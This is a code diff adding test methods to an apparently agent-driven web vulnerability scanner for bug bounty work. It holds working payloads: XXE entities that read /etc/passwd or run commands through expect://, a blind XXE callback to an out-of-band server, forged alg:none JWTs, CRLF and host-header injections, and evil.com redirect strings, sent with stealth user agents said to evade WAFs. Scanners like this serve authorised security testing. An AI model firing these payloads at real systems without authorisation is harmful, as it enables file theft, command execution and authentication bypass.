+            elif wildcard and creds:
+                results.append(
+                    f"[!!!] CORS misconfiguration — ACAO:* combined with credentials (browsers "
+                    f"reject, but the server config is broken).")
+            elif wildcard:
+                results.append(
+                    f"[low] Wildcard CORS — ACAO:* at {url}; only sensitive if the endpoint "
+                    f"returns private data.")
+        if results:
+            return True, self._truncate("\n".join(dict.fromkeys(results)))
+        return True, "[*] CORS properly configured — no origin reflection detected."
+
+    def _tool_open_redirect_test(self, args: dict) -> tuple[bool, str]:
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        param = args.get("param", "url")
+        import urllib.parse
+        # Multiple redirect payloads for bug bounty
+        payloads = [
+            "https://evil.com",
+            "//evil.com",
+            "/\\evil.com",
+            "https://evil.com%00",
+            "https://evil.com%23",
+            "////evil.com",
+            "https:///evil.com",
+            "//%2F/evil.com",
+        ]
+        for payload in payloads:
+            encoded = urllib.parse.quote(payload, safe='')
+            test_url = self._set_url_param(url, param, encoded, encode=False)
+            out, err, code = self._curl(
+                test_url, include_response_headers=True, follow=False,
+                extra="--max-redirs 0", timeout=15)
+            resp = out or err or ""
+            loc = re.search(r"(?im)^location:\s*(.+)$", resp)
+            if not loc:
+                continue
+            loc_val = loc.group(1).strip()
+            # Confirm by the Location's actual destination HOST, not a substring: resolve the value
+            # (normalising '\' which browsers treat as '/') against the request origin, then require
+            # the resolved host to BE the attacker host. This rejects same-origin redirects that
+            # merely carry 'evil.com' inside a query parameter (the old substring false positive).
+            dest = urllib.parse.urljoin(url, loc_val.replace("\\", "/"))
+            host = (urllib.parse.urlsplit(dest).hostname or "").lower()
+            if host == "evil.com" or host.endswith(".evil.com"):
+                return True, self._truncate(
+                    f"[!!!] OPEN REDIRECT CONFIRMED — Location redirects OFF-SITE to attacker host.\n"
+                    f"Payload: {payload}\nLocation: {loc_val}\nResolved host: {host}\nURL: {test_url}")
+        return True, f"[*] No open redirect found on {url} param={param} (no off-site Location host)."
+
+    def _tool_idor_test(self, args: dict) -> tuple[bool, str]:
+        """Test for Insecure Direct Object Reference.
+
+        IDOR is *authorization* failure: accessing another principal's object. The
+        old heuristic (">2 distinct response strings ⇒ potential IDOR") fired on
+        any mix of 200/404/403 sizes and produced constant false positives. This
+        version only flags when MULTIPLE distinct object IDs each return a
+        substantive HTTP 200 body of DIFFERING size (i.e. real, different records
+        are being served for guessed IDs) and makes clear that authenticated
+        access is what makes the signal meaningful.
+        """
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        param = args.get("param", "id")
+        second_cookie = str(args.get("other_cookie", "") or args.get("victim_cookie", ""))
+
+        results = []
+        served = {}   # id -> (code, size)
+        for test_id in ["1", "2", "3", "100", "999", "0", "-1"]:
+            test_url = self._set_url_param(url, param, test_id, encode=True)
+            # _curl injects the session automatically → tests authenticated access.
+            out, err, code = self._curl(
+                test_url, include_response_headers=False, follow=False,
+                extra="-o /dev/null -w '%{http_code}:%{size_download}'", timeout=15)
+            resp = (out or err or "").strip()
+            results.append(f"  {param}={test_id}: {resp}")
+            m = re.match(r'(\d{3}):(\d+)', resp)
+            if m:
+                served[test_id] = (m.group(1), int(m.group(2)))
+
+        ok_objects = {i: sz for i, (c, sz) in served.items() if c == "200" and sz > 64}
+        distinct_sizes = set(ok_objects.values())
+        authed = bool(self._auth_cookies or self._auth_headers)
+
+        # ── TRUE authorization test (cross-identity) — the ONLY way to confirm IDOR. Differing
+        #    response sizes across IDs are NORMAL for any listing endpoint and are NOT IDOR. ──
+        if ok_objects:
+            target_id = next(iter(ok_objects))
+            turl = self._set_url_param(url, param, target_id, encode=True)
+            if second_cookie:
+                v_status, v_size, v_denied, _ = self._fetch_identity(turl, second_cookie)
+                if v_status == "200" and not v_denied and v_size > 64:
+                    return True, self._truncate(
+                        f"[high] IDOR CONFIRMED — object {param}={target_id} is served to a DIFFERENT "
+                        f"account's session (HTTP 200, {v_size}B, no auth wall). Cross-identity object "
+                        f"access proven.\nURL: {turl}")
+                results.insert(0, f"[*] IDOR NOT confirmed: object {param}={target_id} is NOT served to the "
+                                  f"second identity (status {v_status}, denied={v_denied}).")
+                return True, "\n".join(results)
+            if authed:
+                # Object served IDENTICALLY to an ANONYMOUS request while the app uses sessions ⇒
+                # missing authorization on a would-be private object.
+                a_status, a_size, a_denied, _ = self._fetch_identity(turl, "")
+                if (a_status == "200" and not a_denied and a_size > 64
+                        and abs(a_size - ok_objects[target_id]) <= max(64, int(ok_objects[target_id] * 0.1))):
+                    results.insert(0, f"[medium] Object {param}={target_id} is served IDENTICALLY to an "
+                                      f"ANONYMOUS request (no session). If it is meant to be user-private this "
+                                      f"is broken access control — confirm it is not intentionally public.")
+                    return True, "\n".join(results)
+
+        # Enumeration-only signal — explicitly NOT a confirmed IDOR (kills the size-diff FP).
+        if len(ok_objects) >= 2 and len(distinct_sizes) >= 2:
+            results.insert(0, f"[info] {len(ok_objects)} IDs return distinct 200 objects (enumerable). This "
+                              f"is NOT a confirmed IDOR — distinct records are normal for a listing endpoint. "
+                              f"To confirm, pass other_cookie=<second account's session> for a cross-identity "
+                              f"check, or verify these objects are meant to be private.")
+        else:
+            results.insert(0, "[*] No IDOR signal (no multiple distinct 200 objects).")
+        return True, "\n".join(results)
+
+    def _tool_jwt_test(self, args: dict) -> tuple[bool, str]:
+        """Test JWT token for common vulnerabilities."""
+        token = args.get("token", "")
+        url = self._validate_url(args.get("url", "")) if args.get("url") else ""
+        
+        if not token and url:
+            # Try to extract JWT from response (auth-aware: authed responses often carry the token)
+            out, err, code = self._curl(url, head=True, timeout=15)
+            resp = out or err or ""
+            import re as _re
+            jwt_match = _re.search(r'eyJ[A-Za-z0-9_-]+\.eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+', resp)
+            if jwt_match:
+                token = jwt_match.group(0)
+        
+        if not token:
+            return True, "[*] No JWT token found or provided."
+        
+        results = [f"[*] Testing JWT: {token[:50]}..."]
+        
+        # Decode header and payload (base64)
+        parts = token.split(".")
+        if len(parts) != 3:
+            return True, "[*] Invalid JWT format (not 3 parts)."
+        
+        import base64
+        try:
+            # Decode header
+            header_b64 = parts[0] + "=" * (4 - len(parts[0]) % 4)
+            header = base64.urlsafe_b64decode(header_b64).decode("utf-8", errors="replace")
+            results.append(f"Header: {header}")
+            
+            # Sample token uses alg:none — noteworthy but NOT proof the SERVER accepts a
+            # forged none token (that is proven only by the differential test below).
+            if '"alg":"none"' in header.lower().replace(" ", ""):
+                results.append("[*] Sample token header declares alg:none — verify server enforcement (differential test below).")
+            if '"hs256"' in header.lower():
+                results.append("[!] HS256 used - check for algorithm confusion attack (HS256→RS256)")
+            
+            # Decode payload
+            payload_b64 = parts[1] + "=" * (4 - len(parts[1]) % 4)
+            payload = base64.urlsafe_b64decode(payload_b64).decode("utf-8", errors="replace")
+            results.append(f"Payload: {payload}")
+            
+            # Check expiration
+            import json as _json
+            try:
+                payload_data = _json.loads(payload)
+                exp = payload_data.get("exp")
+                if exp:
+                    import time as _time
+                    if exp < _time.time():
+                        results.append("[!] Token EXPIRED!")
+                    else:
+                        results.append(f"[*] Expires: {datetime.fromtimestamp(exp).isoformat()}")
+                else:
+                    results.append("[!] No expiration (exp) claim - token never expires!")
+                
+                if "admin" in str(payload_data).lower() or "role" in str(payload_data).lower():
+                    results.append("[!] Privilege-related claims found - test for privilege escalation")
+            except Exception:
+                pass
+                
+        except Exception as e:
+            results.append(f"[*] Decode error: {e}")
+        
+        # Differential 'none' algorithm test. A bare 200 proves NOTHING — most pages
+        # return 200 regardless of any Authorization header (this was the source of the
+        # JWT-none false positive). Real proof requires: an INVALID token is rejected
+        # AND the forged 'none' token is accepted with real content at the SAME endpoint.
+        none_token = base64.urlsafe_b64encode(b'{"alg":"none","typ":"JWT"}').decode().rstrip("=")
+        none_jwt = f"{none_token}.{parts[1]}."
+        if url:
+            # Route through the central _curl so stealth/WAF flags match the rest of the scan. Keep
+            # use_auth=False so the real session jar is NOT attached — the forged token must stand
+            # alone, or the session cookie would mask the result.
+            def _auth_status(bearer: str) -> tuple:
+                hdrs = {"Authorization": f"Bearer {bearer}"} if bearer else None
+                o, _, _ = self._curl(url, headers=hdrs, use_auth=False, include_response_headers=False,
+                                     follow=False, extra="-o /dev/null -w '%{http_code}:%{size_download}'",
+                                     timeout=15)
+                m = re.match(r'(\d{3}):(\d+)', (o or "").strip())
+                return (m.group(1), int(m.group(2))) if m else ("0", 0)
+
+            none_st = _auth_status(none_jwt)             # forged alg:none token
+            invalid_st = _auth_status("aaaa.bbbb.cccc")  # structurally-invalid token
+            noauth_st = _auth_status("")                 # NO Authorization header
+
+            # A real bypass requires the endpoint to actually GATE access: no-token AND invalid-token
+            # must both be rejected, while the forged 'none' token is accepted with substantive
+            # content. Requiring the no-auth rejection is what removes the false positive on an
+            # endpoint that simply returns 200 to anonymous but 401 to a malformed Bearer.
+            if (noauth_st[0] in ("401", "403", "302") and invalid_st[0] in ("401", "403")
+                    and none_st[0] == "200" and none_st[1] > 64):
+                results.append(
+                    f"[!!!] CRITICAL: JWT 'none' algorithm ACCEPTED — no-token → {noauth_st[0]}, invalid "
+                    f"token → {invalid_st[0]}, forged 'none' token → 200 ({none_st[1]}B). The 'none' token "
+                    f"grants access that neither no-token nor an invalid token gets. Auth bypass CONFIRMED.")
+            elif none_st[0] == "200" and (invalid_st[0] == "200" or noauth_st[0] == "200"):
+                results.append(
+                    "[*] 'none' test INCONCLUSIVE — this endpoint returns 200 with an INVALID token or with "
+                    "NO token, so it does not enforce JWT auth here. NOT a finding (point --url at a "
+                    "JWT-protected endpoint to test properly).")
+            else:
+                results.append(
+                    f"[*] 'none' alg rejected (no-auth={noauth_st[0]}, invalid={invalid_st[0]}, none={none_st[0]}).")
+        else:
+            results.append("[*] No --url given — cannot verify server enforcement; alg:none is UNVERIFIED "
+                           "(do NOT report as a finding without a protected endpoint).")
+
+        return True, "\n".join(results)
+
+    def _tool_xxe_test(self, args: dict) -> tuple[bool, str]:
+        """Deep XML External Entity test: classic + parameter-entity file read,
+        php://filter base64 source disclosure, expect:// command execution, XInclude
+        (works when a DOCTYPE is stripped), across both application/xml and text/xml,
+        plus BLIND out-of-band detection via the OAST server when in-band is silent.
+        Auth-aware and WAF-evading via _curl."""
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+
+        inband = [
+            # classic internal entity
+            '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
+            # parameter entity (bypasses some naive filters)
+            '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY % p SYSTEM "file:///etc/passwd">'
+            '<!ENTITY x "s%p;e">]><r>&x;</r>',
+            # php://filter base64 → source disclosure of /etc/passwd (defeats mangling)
+            '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM '
+            '"php://filter/convert.base64-encode/resource=/etc/passwd">]><foo>&xxe;</foo>',
+            # expect:// wrapper → command execution
+            '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "expect://id">]><foo>&xxe;</foo>',
+            # XInclude (no DOCTYPE needed — for endpoints that strip DOCTYPE)
+            '<?xml version="1.0"?><foo xmlns:xi="http://www.w3.org/2001/XInclude">'
+            '<xi:include parse="text" href="file:///etc/passwd"/></foo>',
+        ]
+        # Baseline: a benign XML doc with NO entities. Any /etc/passwd or uid/gid signature already
+        # present HERE is the app's own content (CTF hint, docs, phpinfo), not XXE — so every in-band
+        # oracle below requires its signature to be ABSENT from this baseline.
+        import base64 as _b64
+        _bl_out, _, _ = self._curl(
+            url, method="POST", data='<?xml version="1.0"?><foo>xxebaseline</foo>',
+            headers={"Content-Type": "application/xml"},
+            include_response_headers=False, follow=False, timeout=15)
+        baseline = _bl_out or ""
+        pw_in_base = ("root:x:0:0:" in baseline)
+        id_in_base = bool(re.search(r'uid=\d+.*gid=\d+', baseline))
+
+        def _b64_passwd(body: str) -> str:
+            for blob in re.findall(r'[A-Za-z0-9+/]{40,}={0,2}', body):
+                try:
+                    dec = _b64.b64decode(blob + "=" * (-len(blob) % 4)).decode("utf-8", "ignore")
+                except Exception:
+                    continue
+                if "root:x:0:0:" in dec:
+                    return dec
+            return ""
+
+        for ct in ("application/xml", "text/xml"):
+            for payload in inband:
+                out, err, _ = self._curl(
+                    url, method="POST", data=payload, headers={"Content-Type": ct},
+                    include_response_headers=False, follow=False, timeout=20)
+                resp = out or err or ""
+                if "root:x:0:0:" in resp and not pw_in_base:
+                    return True, self._truncate(
+                        f"[!!!] XXE CONFIRMED - /etc/passwd disclosed (Content-Type {ct}, absent from baseline)!\n"
+                        f"Payload: {payload[:130]}\n\n{resp[:800]}")
+                if re.search(r'uid=\d+.*gid=\d+', resp) and not id_in_base:
+                    return True, self._truncate(
+                        f"[!!!] XXE→RCE CONFIRMED via expect:// (Content-Type {ct}, absent from baseline)!\n\n{resp[:400]}")
+                if "base64" in payload and not pw_in_base:
+                    dec = _b64_passwd(resp)
+                    if dec:
+                        return True, self._truncate(
+                            f"[!!!] XXE CONFIRMED via php://filter base64 (Content-Type {ct})!\n\n{dec[:500]}")
+
+        # Blind (OOB) XXE — external entity beacons to the OAST server.
+        if getattr(self, "_oob_server", None) and getattr(self._oob_server, "is_active", False):
+            try:
+                oob = self._oob_server.generate_payload("xxe", url, "")
+                cb, cid = oob.get("http_callback", ""), oob.get("canary_id", "")
+                if cb:
+                    p = (f'<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "{cb}">]>'
+                         f'<foo>&xxe;</foo>')
+                    self._curl(url, method="POST", data=p, headers={"Content-Type": "application/xml"},
+                               include_response_headers=False, follow=False, timeout=20)
+                    import time as _t
+                    _t.sleep(4)
+                    if self._oob_server.has_interaction(cid, wait_seconds=5):
+                        return True, self._truncate(
+                            f"[!!!] BLIND XXE CONFIRMED via OOB callback — target parsed an external "
+                            f"entity and beaconed to {cb} (canary {cid}).")
+            except Exception as _e:
+                logger.debug(f"[xxe oob] {_e}")
+
+        return True, ("[*] XXE not detected (in-band file read / php filter / expect / XInclude / OOB). "
+                      "Endpoint may not parse XML or blocks external entities.")
+
+    def _tool_crlf_test(self, args: dict) -> tuple[bool, str]:
+        """Deep CRLF / HTTP response-splitting test. Injects a UNIQUE canary header
+        via CR-LF (and LF-only, and double-URL-encoded for apps that decode twice),
+        plus a Set-Cookie split, then confirms the canary lands in the RESPONSE
+        HEADER block (not the body — avoids reflection false positives). Auth-aware."""
+        import uuid as _uuid
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        param = args.get("param", "")
+        can = _uuid.uuid4().hex[:8]
+        hdr_name = f"x-crlf-{can}"
+        payloads = [
+            f"%0d%0a{hdr_name}: injected",          # CRLF
+            f"%0a{hdr_name}: injected",             # LF only (many servers accept)
+            f"%E5%98%8A%E5%98%8D{hdr_name}: injected",  # unicode CRLF (ｊ overlong trick)
+            f"%250d%250a{hdr_name}: injected",      # double URL-encoded (decoded twice)
+            f"%0d%0aSet-Cookie: crlf{can}=1",       # response header (cookie) injection
+        ]
+        for payload in payloads:
+            # The payload carries pre-encoded CRLF (%0d%0a) plus a header "name: value" that contains
+            # a literal space — encode the space to %20 so curl's request line is not mangled (a raw
+            # space would split the URL and the injected header would never be sent), but keep the
+            # %0d%0a verbatim (encode=False / no re-quoting of '%').
+            safe_payload = payload.replace(" ", "%20")
+            if param:
+                test_url = self._set_url_param(url, param, safe_payload, encode=False)
+            else:
+                test_url = f"{url.rstrip('/')}/{safe_payload}"
+            # head=True → response headers only, so a canary here proves header injection
+            # (not mere body reflection). Auth-aware via _curl.
+            out, err, _ = self._curl(test_url, head=True, timeout=15)
+            head_block = (out or err or "")
+            low = head_block.lower()
+            if f"{hdr_name}: injected" in low:
+                return True, self._truncate(
+                    f"[!!!] CRLF INJECTION / HTTP RESPONSE SPLITTING CONFIRMED!\n"
+                    f"Injected header '{hdr_name}' appears in the RESPONSE headers.\n"
+                    f"Payload: {payload}\nParam: {param or '(path)'}\nURL: {url}\n\n{head_block[:400]}")
+            if f"set-cookie: crlf{can}=1" in low:
+                return True, self._truncate(
+                    f"[!!!] CRLF INJECTION CONFIRMED — attacker-controlled Set-Cookie injected "
+                    f"(session fixation / cache issues).\nPayload: {payload}\nURL: {url}")
+        return True, f"[*] CRLF injection not detected for {url} (param {param or '(path)'})."
+
+    def _tool_host_header_test(self, args: dict) -> tuple[bool, str]:
+        """Host-header / X-Forwarded-Host injection. Uses a UNIQUE canary host (not fixed strings
+        like 'localhost'/'evil.com' that appear naturally in nav/sitemaps) and confirms ONLY when the
+        canary is reflected in the response AND absent from the baseline — a redirect Location /
+        absolute-URL / <base href> context is rated high (password-reset poisoning / cache). Routes
+        through the central _curl so auth + stealth + WAF flags match the rest of the scan (the old
+        version hand-built raw `curl` via _ssh, unauthenticated)."""
+        import uuid as _uuid
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+        canary = f"evil{_uuid.uuid4().hex[:10]}.example.com"
+        base_out, _, _ = self._curl(url, include_response_headers=True, follow=False, timeout=15)
+        baseline = (base_out or "").lower()
+        if canary in baseline:                       # astronomically unlikely, but stay correct
+            return True, "[*] Host-header test inconclusive (canary collision)."
+        header_sets = [
+            {"Host": canary},
+            {"X-Forwarded-Host": canary},
+            {"X-Forwarded-Host": canary, "X-Host": canary, "X-Forwarded-Server": canary},
+        ]
+        for hdrs in header_sets:
+            out, _, _ = self._curl(url, headers=hdrs, include_response_headers=True, follow=False, timeout=15)
+            resp = out or ""
+            low = resp.lower()
+            if canary not in low:
+                continue
+            # Reflected AND absent from baseline → real injection. Classify the context.
+            in_redirect = bool(re.search(
+                rf'(?im)^(location|content-location|refresh)\s*:[^\n]*{re.escape(canary)}', resp))
+            in_abs_url = bool(re.search(
+                rf'(?i)(https?://{re.escape(canary)}|<base[^>]+href=["\']?https?://{re.escape(canary)})', resp))
+            if in_redirect or in_abs_url:
+                return True, self._truncate(
+                    f"[high] HOST-HEADER INJECTION — attacker host '{canary}' (sent via {list(hdrs)}) is "
+                    f"reflected into a {'redirect Location' if in_redirect else 'absolute URL / <base>'} and "
+                    f"is absent from the baseline. Enables password-reset poisoning / web-cache poisoning.\n"
+                    f"URL: {url}")
+            return True, self._truncate(
+                f"[medium] Host header '{canary}' (via {list(hdrs)}) reflected in the response body "
+                f"(absent from baseline). Confirm it reaches a security-relevant sink (reset link, "
+                f"absolute URL, cache key) before rating high.\nURL: {url}")
+        return True, f"[*] No host-header injection on {url} (canary not reflected)."
+
+    def _tool_cache_poison_test(self, args: dict) -> tuple[bool, str]:
+        """Web cache poisoning via unkeyed headers. Uses a UNIQUE canary host (not a fixed '/admin' /
+        'evil.com' substring that occurs naturally on nearly every site), requires the canary to be
+        REFLECTED in the response AND ABSENT from a baseline fetch, and rates HIGH only when a cache
+        indicator proves the response is cacheable. Routes through the central _curl (auth/stealth/WAF)
+        — the old version hand-built raw curl via _ssh and flagged any page containing '/admin'."""
+        import uuid as _uuid
+        url = self._validate_url(args.get("url", ""))
+        if not url:
+            return False, "ERROR: Invalid URL"
+
+        bout, _, _ = self._curl(url, include_response_headers=True, follow=False, timeout=15)
+        baseline = bout or ""
+        base_low = baseline.lower()
+
+        def _cacheable(resp: str) -> bool:
+            if re.search(r'(?im)^(x-cache|cf-cache-status|age|x-varnish|x-cache-hits|x-drupal-cache|'
+                         r'x-proxy-cache|fastly-|x-served-by)\s*:', resp):
+                return True
+            return bool(re.search(r'(?im)^cache-control\s*:[^\n]*\bpublic\b', resp)) and \
+                not re.search(r'(?im)^cache-control\s*:[^\n]*\b(no-store|private)\b', resp)
+
+        # 1) Unkeyed-header reflection → cache poisoning (the canonical oracle).
+        canary = f"cp{_uuid.uuid4().hex[:8]}.example.com"
+        if canary not in base_low:
+            for hdr in ("X-Forwarded-Host", "X-Forwarded-Server", "X-Host", "X-Forwarded-Scheme"):
+                val = canary if hdr != "X-Forwarded-Scheme" else f"http://{canary}"
+                out, _, _ = self._curl(url, headers={hdr: val}, include_response_headers=True,
+                                       follow=False, timeout=15)
+                resp = out or ""
+                if canary in resp.lower() and canary not in base_low:
+                    if _cacheable(resp):
+                        return True, self._truncate(
+                            f"[high] WEB CACHE POISONING — unkeyed header '{hdr}: {canary}' is reflected in "
+                            f"the response (absent from baseline) AND the response is cacheable, so a "
+                            f"poisoned entry can be served to other users.\nURL: {url}")
+                    return True, self._truncate(
+                        f"[low] Unkeyed header '{hdr}: {canary}' is reflected (absent from baseline) but no "
+                        f"cache indicator was seen — confirm cacheability before rating higher.\nURL: {url}")
+
+        # 2) Routing-override headers (ACL bypass), conservative: a BOGUS override path must change the
+        #    response vs baseline (proving the header is honored). Not a '/admin' substring match.
+        results = []
+        for hdr in ("X-Original-URL", "X-Rewrite-URL"):
+            probe = f"/zz-{_uuid.uuid4().hex[:6]}"
+            out, _, _ = self._curl(url, headers={hdr: probe}, include_response_headers=True,
+                                   follow=False, timeout=15)
+            resp = out or ""
+            if resp and not self._looks_like_block(resp) and self._len_ratio(resp, baseline) < 0.7:
+                results.append(f"[medium] Routing-override header '{hdr}' appears honored (a bogus path "
+                               f"changed the response vs baseline) — test access-control bypass to internal "
+                               f"paths (e.g. /admin) manually.")
+        if results:
+            return True, self._truncate("\n".join(results) + f"\nURL: {url}")
+        return True, f"[*] No cache-poisoning / routing-override vector detected on {url}."
+
+    def _tool_web_audit(self, args: dict) -> tuple[bool, str]:
+        from agenticscanner.scanners.web_audit import run_web_audit_sync
+        import random
+        url = self._validate_url(args.get("url", "")) or self._get_target()
+        if not url:
+            return False, "ERROR: Invalid URL"
+        if not url.startswith("http"):
+            url = "http://" + url
+        try:
+            max_pages = int(args.get("max_pages", 25))
+        except (TypeError, ValueError):
+            max_pages = 25
+        max_pages = max(1, min(max_pages, 60))
+        # Same stealth + auth posture as _curl so the audit blends in and rides the session.
+        headers = {
+            "User-Agent": random.choice(self._REAL_USER_AGENTS),
+            "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+            "Accept-Language": "en-US,en;q=0.9",
+        }
+        for k, v in (self._auth_headers or {}).items():
+            headers[k] = v
+        if self._auth_cookies:
+            headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self._auth_cookies.items())
+        oob = None
+        if self._oob_server:
+            try:
+                active = self._oob_server.is_active() if callable(getattr(self._oob_server, "is_active", None)) \
+                    else bool(getattr(self._oob_server, "is_active", False))
+                if active:
+                    oob = self._oob_server
+                    try:
+                        oob._wa_target = url
+                    except Exception:
+                        pass
+            except Exception:
+                oob = None
+        proxy = os.getenv("WEB_AUDIT_PROXY", "")  # optional Kali SOCKS/HTTP proxy for Kali-only targets
+        # Headless render-crawl (Playwright): discover XHR/fetch API calls, SPA routes and forms the
+        # HTTP crawler can't see on modern/SPA apps, and feed them to the deterministic auditor as
+        # extra_requests. Gated by env (default on) + arg; fully best-effort (never fails the audit).
+        extra_requests, rc_note = [], ""
+        render = str(args.get("render", os.getenv("WEB_AUDIT_RENDER", "true"))).lower() in ("true", "1", "yes")
+        if render:
+            try:
+                extra_requests, rc_note = self._render_crawl_endpoints(url, headers=headers)
+            except Exception as e:
+                rc_note = f"render-crawl error: {type(e).__name__}"
+        try:
+            result = run_web_audit_sync(
+                url, oob=oob, proxy=proxy, max_pages=max_pages,
+                headers=headers, time_checks=True, extra_requests=extra_requests)
+        except Exception as e:
+            return False, f"web_audit error: {type(e).__name__}: {e}"
+        if result.get("error"):
+            return False, f"web_audit error: {result['error']}"
+
+        findings = result.get("findings", [])
+        discovered = result.get("discovered", [])
+        self._ingest_web_audit(url, result)
+
+        lines = [f"[web_audit] crawled {result.get('pages', 0)} page(s), "
+                 f"{result.get('insertion_points', 0)} insertion point(s), "
+                 f"{len(findings)} finding(s), {len(discovered)} URL(s) discovered."]
+        if rc_note:
+            lines.append(f"[render-crawl] {rc_note}")
+        confirmed = [f for f in findings if f.get("verified")]
+        if confirmed:
+            lines.append(f"\n[!!!] CONFIRMED ({len(confirmed)}):")
+            for f in confirmed[:30]:
+                lines.append(f"  [{(f.get('severity', '?')).upper()}] {f.get('category')} in "
+                             f"'{f.get('param', '')}' @ {f.get('url', '')}\n       {str(f.get('evidence', ''))[:160]}")
+        other = [f for f in findings if not f.get("verified")]
+        if other:
+            lines.append(f"\n[*] Passive/unverified ({len(other)}):")
+            for f in other[:15]:
+                lines.append(f"  [{f.get('severity', '?')}] {f.get('category')} @ {f.get('url', '')}")
+        if discovered:
+            lines.append("\nDiscovered URLs (sample):")
+            lines.extend(f"  {u}" for u in discovered[:25])
+        return True, self._truncate("\n".join(lines), 9000)
+
